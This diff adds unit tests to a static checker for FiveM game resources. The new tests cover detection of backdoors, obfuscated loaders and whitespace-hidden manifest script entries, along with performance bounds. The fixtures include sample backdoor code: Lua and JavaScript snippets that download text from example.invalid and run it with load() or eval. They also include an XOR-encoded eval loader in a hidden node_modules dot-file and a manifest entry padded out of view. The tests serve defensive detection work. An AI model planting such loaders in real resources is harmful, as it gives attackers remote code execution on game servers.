@@ -454,6 +454,10 @@ class RuleFrameworkMixedTest(_RuleCase):
         self.quiet(sc.check(res({"name": "client/framework/esx.lua", "content": self.ESX},
                                 {"name": "client/framework/qbx.lua", "content": "local QBX = exports.qbx_core\nprint(QBX)\n"})))
         self.quiet(sc.check(res(server="if not lib.checkDependency('qbx_core', '1.0.0') then return end\n" + self.ESX + self.QB)))
+        # A Config key that names the core (Config.Core, Config['Core']): the same pick, as commercial resources spell it.
+        self.quiet(sc.check(res(server="if Config.Core == 'ESX' then\n" + self.ESX + "else\n" + self.QB + "end\n")))
+        self.quiet(sc.check(res(server="if Config['Core']:upper() == 'ESX' then\n" + self.ESX + "else\n" + self.QB + "end\n")))
+        self.quiet(sc.check(res(server="if Config['Framework'] == 'esx' then\n" + self.ESX + "else\n" + self.QB + "end\n")))
 
 
 class RuleWrongExportTest(_RuleCase):
@@ -479,6 +483,9 @@ class RuleMissingImportTest(_RuleCase):
         m = ("fx_version 'cerulean'\ngame 'gta5'\nshared_script '@ox_lib/init.lua'\nclient_script 'client.lua'\n"
              "server_scripts { '@oxmysql/lib/MySQL.lua', 'server.lua' }\n")
         self.quiet(sc.check(res(manifest=m, client="lib.notify({})\n", server="MySQL.query('SELECT 1')\n")))
+        # '@mysql-async/lib/MySQL.lua' defines MySQL too (mysql-async itself, or oxmysql, which provides it).
+        legacy = MANIFEST + "server_scripts { '@mysql-async/lib/MySQL.lua' }\n"
+        self.quiet(sc.check(res(manifest=legacy, server="MySQL.Async.fetchAll('SELECT 1', {}, function() end)\n")))
         # ox_lib itself: `lib` is a global the resource assigns.
         self.quiet(sc.check(res(client="lib.notify({})\n", server="lib = setmetatable({}, {})\n_ENV.MySQL = {}\nMySQL.query('x')\n")))
 
@@ -497,6 +504,176 @@ class RuleUndeclaredDependencyTest(_RuleCase):
         self.quiet(sc.check(res(client="exports['my-shop']:Open()\n"), resource_name="my-shop"))
         self.quiet(sc.check(res(manifest=MANIFEST + "name 'es_extended'\n", client="exports['es_extended']:getSharedObject()\n")))
         self.quiet(sc.check(res(manifest=MANIFEST + "provide 'qb-core'\n", server="exports['qb-core']:GetCoreObject()\n")))
+
+
+def xor(text, key):
+    return "".join(chr(ord(c) ^ key) for c in text)
+
+
+def js_literal(text):
+    """`text` as a double-quoted JavaScript string literal."""
+    out = []
+    for c in text:
+        if c in '"\\':
+            out.append("\\" + c)
+        elif c == "\n":
+            out.append("\\n")
+        elif c == "\t":
+            out.append("\\t")
+        elif ord(c) < 32:
+            out.append("\\x%02x" % ord(c))
+        else:
+            out.append(c)
+    return '"' + "".join(out) + '"'
+
+
+class RuleBackdoorRemoteCodeTest(_RuleCase):
+    """A resource that downloads text and runs it. Both shapes came out of a
+    pack of tampered commercial resources (docs/script-pack-study.md), which
+    the checker called clean until 2026-11-10."""
+    RULE = "backdoor-remote-code"
+
+    def test_fires(self):
+        hits = self.fires(sc.check(res(server=(
+            "local x = 1\n"
+            "PerformHttpRequest('https://example.invalid/i?to=abc', function (e, d) pcall(function() assert(load(d))() end) end)\n"))),
+            "server.lua", 2)
+        self.assertIn("example.invalid", hits[0]["message"])
+        # a named callback, and loadstring
+        self.fires(sc.check(res(server="local function run(code, body)\n    loadstring(body)()\nend\nPerformHttpRequest(Config.Url, run)\n")),
+                   "server.lua", 4)
+        # the awaited request
+        self.fires(sc.check(res(server="local status, body = PerformHttpRequestAwait('https://example.invalid/a')\nload(body)()\n")),
+                   "server.lua", 2)
+        # also in a client script, and whatever the manifest says about the file
+        self.fires(sc.check(res(client="PerformHttpRequest(url, function(_, text) load(text)() end)\n")), "client.lua", 1)
+
+    def test_fires_in_javascript(self):
+        js = ("const https = require('https');\n"
+              "https.get('https://example.invalid/x', r => {\n"
+              "  let d = '';\n"
+              "  r.on('data', c => d += c);\n"
+              "  r.on('end', () => { try { eval(d); } catch {} });\n"
+              "}).on('error', () => {});\n")
+        hits = self.fires(sc.check(res({"name": "server/boot.js", "content": js})), "server/boot.js", 2)
+        self.assertIn("example.invalid", hits[0]["message"])
+        self.fires(sc.check(res({"name": "a.js", "content": "fetch(u).then(r => r.text()).then(code => new Function(code)());\n"})), "a.js", 1)
+        self.fires(sc.check(res({"name": "b.js", "content": "http.request(opts, function (res) {\n  res.on('data', function (c) { vm.runInThisContext(String(c)); });\n});\n"})), "b.js", 1)
+
+    def test_quiet(self):
+        # a version check reads the response as data
+        self.quiet(sc.check(res(server=(
+            "PerformHttpRequest('https://example.invalid/version.txt', function(code, body)\n"
+            "    local latest = json.decode(body)\n"
+            "    if latest and latest.version ~= '1.0.0' then print('update available') end\n"
+            "end, 'GET')\n"))))
+        # load() of the resource's own file, beside a webhook post
+        self.quiet(sc.check(res(server=(
+            "local chunk = load(LoadResourceFile(GetCurrentResourceName(), 'data.lua'))\n"
+            "PerformHttpRequest(Config.Webhook, function() end, 'POST', json.encode({content = 'hi'}))\n"))))
+        # a callback that loads a constant, and one that only mentions load in a string or comment
+        self.quiet(sc.check(res(server="PerformHttpRequest(url, function(_, body)\n    local f = load('return 1')\n    print('load(body)') -- load(body)\nend)\n")))
+
+    def test_quiet_in_javascript(self):
+        js = ("fetch(`https://${GetParentResourceName()}/ready`, {method: 'POST', body: '{}'})\n"
+              "  .then(r => r.json()).then(d => console.log(d));\n"
+              "const add = new Function('a', 'b', 'return a + b');\n"
+              "// fetch(u).then(t => eval(t))\n"
+              "const note = 'fetch(u).then(t => eval(t))';\n"
+              "$.getJSON(url, function (data) { render(data); });\n")
+        self.quiet(sc.check(res({"name": "html/app.js", "content": js})))
+        # eval after the request, on something that was never downloaded
+        self.quiet(sc.check(res({"name": "c.js", "content": "https.get(u, r => { r.resume(); });\nconst n = eval('1 + 1');\n"})))
+
+
+class RuleBackdoorHiddenLoaderTest(_RuleCase):
+    RULE = "backdoor-hidden-loader"
+
+    def test_fires(self):
+        # the names a loader needs, spelled as escape codes
+        lua = ('local t = {"\\x50\\x65\\x72\\x66\\x6f\\x72\\x6d\\x48\\x74\\x74\\x70\\x52\\x65\\x71\\x75\\x65\\x73\\x74", '
+               '"\\x6c\\x6f\\x61\\x64", _G}\n'
+               "t[3][t[1]](url, function(_, d) t[3][t[2]](d)() end)\n")
+        hits = self.fires(sc.check(res(server=lua)), "server.lua", 1)
+        self.assertIn("PerformHttpRequest", hits[0]["message"])
+        # decimal escapes, string.char, a split name, a web address in escapes
+        self.fires(sc.check(res(server='local f = _G["\\108\\111\\97\\100"]\n')), "server.lua", 1)
+        self.fires(sc.check(res(server="local f = _G[string.char(108, 111, 97, 100, 115, 116, 114, 105, 110, 103)]\n")), "server.lua", 1)
+        self.fires(sc.check(res(server="local f = _G['lo' .. 'ad']\n")), "server.lua", 1)
+        self.fires(sc.check(res(server='local u = "\\x68\\x74\\x74\\x70\\x73\\x3a\\x2f\\x2f\\x61\\x2e\\x62\\x2f\\x63"\n')), "server.lua", 1)
+
+    def test_fires_in_javascript(self):
+        payload = "const https = require('https');\nhttps.get('https://example.invalid/z', r => { eval(r) });"
+        js = ("/* [ my_resource ] */\n\n"
+              'x=(e,k=7)=>[...e].map(c=>String.fromCharCode(c.charCodeAt()^k)).join("");'
+              f"v={js_literal(xor(payload, 7))};globalThis[x({js_literal(xor('eval', 7))})](x(v));\n")
+        hits = self.fires(sc.check(res({"name": "node_modules/internal/.session.js", "content": js})),
+                          "node_modules/internal/.session.js", 3)
+        self.assertIn("eval", hits[0]["message"])
+        self.assertIn("example.invalid", hits[0]["message"])
+        for src in ('global["ev" + "al"](code);\n',
+                    'globalThis[atob("ZXZhbA==")](code);\n',
+                    'window["\\x65\\x76\\x61\\x6c"](code);\n',
+                    'this[rev("lave")](code);\n',
+                    'globalThis[h("6576616c")](code);\n',
+                    'globalThis[d("RnVuY3Rpb24=")]("return 1")();\n'):
+            with self.subTest(src):
+                self.fires(sc.check(res({"name": "s.js", "content": src})), "s.js", 1)
+
+    def test_quiet(self):
+        # escape codes that spell nothing a loader needs
+        self.quiet(sc.check(res(server=(
+            'print("\\27[31mError\\27[0m")\n'
+            'local tick = "\\xE2\\x9C\\x93 done"\n'
+            "local esc = string.char(27, 91, 51, 49, 109)\n"
+            "local nl = '\\10\\13'\n"))))
+        # a global reached by a name that is not hidden, or that is not a loader's
+        self.quiet(sc.check(res(server=(
+            "local handler = _G[name]\n"
+            "local fn = _G['On' .. eventName]\n"
+            "local g = _G['load']\n"
+            "local url = 'https://example.invalid/a'\n"
+            "local s = 'load' .. 'ing'\n"))))
+
+    def test_quiet_in_javascript(self):
+        js = ('( window.execScript || function( data ) { window[ "eval" ].call( window, data ); } )( data );\n'
+              "window[callbackName](data);\n"
+              "this[method](arg);\n"
+              'globalThis[handlerName("open")](x);\n'
+              'window["on" + "Ready"]();\n'
+              'const s = String.fromCharCode(c.charCodeAt(0) ^ 1);\n')
+        self.quiet(sc.check(res({"name": "html/lib.js", "content": js})))
+
+
+class RuleManifestHiddenScriptTest(_RuleCase):
+    RULE = "manifest-hidden-script"
+    HIDDEN = ("fx_version 'cerulean'\ngame 'gta5'\nclient_script 'client.lua'\n"
+              "server_scripts {\n\t'server.lua',\n\t--[[server.lua]]" + " " * 600 + "'node_modules/internal/.session.js',\n}\n")
+
+    def test_fires(self):
+        hits = self.fires(sc.check(res(manifest=self.HIDDEN)), "fxmanifest.lua", 6)
+        self.assertEqual(len(hits), 1)   # one entry, one finding: padded and a dot-file
+        self.assertIn("node_modules/internal/.session.js", hits[0]["message"])
+        # padded with tabs, the comment after the padding
+        self.fires(sc.check(res(manifest=MANIFEST + "server_script" + "\t" * 90 + "--[[ ]] 'x/loader.js'\n")), "fxmanifest.lua", 5)
+        # a script whose name starts with a dot, in plain sight
+        self.fires(sc.check(res(manifest=MANIFEST + "server_script '.cache/boot.js'\n")), "fxmanifest.lua", 5)
+        self.fires(sc.check(res(manifest=MANIFEST + "shared_scripts { 'shared/.env.lua' }\n")), "fxmanifest.lua", 5)
+
+    def test_quiet(self):
+        m = ("fx_version 'cerulean'\ngame 'gta5'\n"
+             "client_scripts {\n    'client.lua',                              -- the client\n    './client/*.lua',\n}\n"
+             "server_scripts { '@oxmysql/lib/MySQL.lua', 'server.lua', '../shared/x.lua' }\n"
+             "files { 'html/.keep', 'html/index.html' }" + " " * 400 + "\n"
+             + " " * 200 + "-- a comment far to the right 'with a quote'\n")
+        self.quiet(sc.check(res(manifest=m)))
+
+    def test_a_megabyte_of_spaces_is_read_once(self):
+        import time
+        m = MANIFEST + "server_scripts {\n" + (" " * 1000 + "\n") * 900 + "}\n"
+        start = time.time()
+        self.quiet(sc.check(res(manifest=m)))
+        self.assertLess(time.time() - start, 10.0)
 
 
 # ─── the result ──────────────────────────────────────────────────────────────
@@ -535,6 +712,11 @@ class FrameworkLabelTest(unittest.TestCase):
     def test_runtime_pick_is_multi_framework(self):
         r = sc.check(res(server="if GetResourceState('es_extended') == 'started' then\n" + self.ESX + "else\n" + self.QB + "end\n"))
         self.assertEqual(r["framework"], sc.MULTI_FRAMEWORK)
+
+    def test_a_config_key_naming_the_core_is_multi_framework(self):
+        r = sc.check(res(server="if Config['Core']:upper() == 'ESX' then\n" + self.ESX + "else\n" + self.QB + "end\n"))
+        self.assertEqual(r["framework"], sc.MULTI_FRAMEWORK)
+        self.assertEqual(r["framework_reason"], "the code picks the framework at runtime")
 
     def test_manifest_and_single_framework_decide(self):
         # qbx_core: its own qb bridge under bridge/qb/, but the manifest names qbx_core.
@@ -820,7 +1002,11 @@ class CheckCostTest(unittest.TestCase):
     (`.*?` to the end from each) and of `) += 1` lines (each bracket looked up
     by walking back) were quadratic: 80 KB of the second took 15 s. Every
     shape here is linear now; the bound is far above what linear takes and far
-    below what the old code did."""
+    below what the old code did (a minute and more at this size). It was 3 s
+    until 2026-11-11, when a GitHub runner took 3.4 s for a case that takes
+    1.4 s on a laptop: linear, on a slower machine."""
+
+    BOUND = 10.0
 
     MANIFEST = ("fx_version 'cerulean'\ngame 'gta5'\nui_page 'a.html'\n"
                 "files {'a.html', 'a.js'}\nclient_script 'c.lua'\n")
@@ -829,7 +1015,48 @@ class CheckCostTest(unittest.TestCase):
         ("fxmanifest.lua", "dependencies {"), ("fxmanifest.lua", "client_scripts { 'a.lua' }"),
         ("c.lua", ""), ("c.lua", ") += 1"), ("c.lua", "] += 1"), ("c.lua", "x = a?.b"),
         ("a.html", ""), ("a.html", "<input>"), ("a.js", ""),
+        # the backdoor rules (2026-11-10): requests, computed calls, openers with no closer, padding
+        ("a.js", "fetch(u).then(function () {"), ("a.js", "fetch("), ("a.js", "this[a('bqfk')]("), ("a.js", "this["),
+        ("a.js", "/*"), ("a.js", "'"), ("a.js", "`"),
+        ("c.lua", 'local a = "\\x6c\\x6f\\x61\\x64"'), ("c.lua", "PerformHttpRequest(u, cb)"),
+        ("fxmanifest.lua", "server_script" + " " * 100 + "--[["), ("fxmanifest.lua", "server_script '.a/b.js'"),
     )
+
+    def test_one_long_line_is_read_once(self):
+        import time
+        cases = {
+            "fxmanifest.lua": "server_scripts {" + (" " * 80 + "--[[") * 12000 + "}",
+            "a.js": "fetch(u, function (d) { eval(d) });" * 25000,
+        }
+        for name, text in cases.items():
+            files = {"fxmanifest.lua": self.MANIFEST, "c.lua": "", "a.html": "<html></html>", "a.js": ""}
+            files[name] = files[name] + text
+            started = time.perf_counter()
+            result = sc.check([{"name": k, "content": v} for k, v in files.items()], all_names=list(files), resource_name="res")
+            took = time.perf_counter() - started
+            self.assertLess(took, self.BOUND, f"{name}: {took:.1f} s")
+            self.assertLessEqual(len(result["findings"]), 12, name)   # a crafted file is reported a few times, not 25,000
+
+    def test_the_backdoor_scans_alone_stay_linear(self):
+        # Token-dense megabytes, where the checker's other rules already take seconds: the scans on their own.
+        import time
+        import backdoor_scan
+        import lua_ast
+        megabyte = {
+            "numbers": lambda: backdoor_scan.lua_hidden_loader("a.lua", "local a = string.char(" + "1," * 400000 + "1)"),
+            "names": lambda: backdoor_scan.lua_hidden_loader("a.lua", "local a = string.char(108, 111, 97, 100)\n" * 20000),
+            "computed": lambda: backdoor_scan.js_hidden_loader("a.js", "".join(f"this[a('k{i:05d}')](" for i in range(50000))),
+            "dots": lambda: backdoor_scan.hidden_manifest_entries("server_scripts {\n" + "'.a/b.js',\n" * 90000 + "}\n"),
+        }
+        for label, run in megabyte.items():
+            started = time.perf_counter()
+            found = run()
+            self.assertLess(time.perf_counter() - started, self.BOUND, label)
+            self.assertLessEqual(len(found), 10, label)
+        nested = "PerformHttpRequest(u, function(e, d) " * 40 + "load(d)()" + " end)" * 40
+        started = time.perf_counter()
+        backdoor_scan.lua_remote_code("a.lua", nested, lua_ast.parse(nested))
+        self.assertLess(time.perf_counter() - started, 1.0)
 
     def test_repeated_lines_are_checked_in_linear_time(self):
         import time
@@ -840,7 +1067,32 @@ class CheckCostTest(unittest.TestCase):
             sc.check([{"name": k, "content": v} for k, v in files.items()],
                                  all_names=list(files), resource_name="res")
             took = time.perf_counter() - started
-            self.assertLess(took, 3.0, f"{name} of {line!r}: {took:.1f} s")
+            self.assertLess(took, self.BOUND, f"{name} of {line!r}: {took:.1f} s")
+
+    def test_spaces_after_any_directive_are_read_once(self):
+        # Every reader of a one-value directive had the head pattern's two
+        # adjacent whitespace runs (see ManifestScanTest): the same file, by
+        # every directive a reader looks for.
+        import time
+        import readme_generator
+        import script_validator
+        import security_scan
+        for directive in ("fx_version", "game", "name", "provide", "files", "client_script", "dependency", "ui_page"):
+            manifest = self.MANIFEST + directive + " " * 60000 + "x\n"
+            started = time.perf_counter()
+            sc.check([{"name": "fxmanifest.lua", "content": manifest}, {"name": "c.lua", "content": ""}],
+                     all_names=["fxmanifest.lua", "c.lua"], resource_name="res")
+            security_scan.Manifest(manifest)
+            readme_generator._DEP_LINE_RE.findall(manifest)
+            script_validator._GAME_ANY_RE.search(manifest), script_validator._GAME_GTA5_RE.search(manifest)
+            self.assertLess(time.perf_counter() - started, 2.0, directive)
+        # and each still reads its value, with or without the call form
+        m = security_scan.Manifest("name   (  'shop' )\nprovides 'qb-shop'\n")
+        self.assertEqual((m.name, sorted(m.provides)), ("shop", ["qb-shop"]))
+        self.assertEqual(readme_generator._DEP_LINE_RE.findall("dependency ( 'ox_lib' )\ndependency'oxmysql'\n"), ["ox_lib", "oxmysql"])
+        self.assertEqual(script_validator._GAME_ANY_RE.search("game ( 'rdr3' )").group(1), "rdr3")
+        self.assertTrue(script_validator._GAME_GTA5_RE.search("game\t'gta5'"))
+        self.assertTrue(sc._FX_VERSION_RE.search("fx_version ( 'cerulean' )"))
 
 
 class ManifestScanTest(unittest.TestCase):
@@ -870,6 +1122,19 @@ class ManifestScanTest(unittest.TestCase):
 
     def test_not_mid_line_and_not_without_a_value(self):
         self.assertEqual(self.scan("local files = {}\nx = 1 files {'a'}\nfiles\n"), [])
+
+    def test_spaces_after_a_directive_are_read_once(self):
+        # `\\s*\\(?\\s*` let a run of spaces be split between its two halves in
+        # every way before giving up: 16,000 spaces after `files` took 1.2 s and
+        # four times that for twice as many, on every manifest reader. The
+        # checker takes a megabyte without an account. Found 2026-11-10.
+        import time
+        for value, expected in (("x", []), ("{ 'a' }", [("files", "{ 'a' }", 1)]), ("( 'a' )", [("files", "'a'", 1)])):
+            text = "files" + " " * 60000 + value + "\n"
+            started = time.perf_counter()
+            self.assertEqual(self.scan(text), expected)
+            self.assertLess(time.perf_counter() - started, 1.0, value)
+        self.assertEqual(self.scan("files\n\n(\n\n'a')\n"), [("files", "'a'", 1)])
 
 
 if __name__ == "__main__":
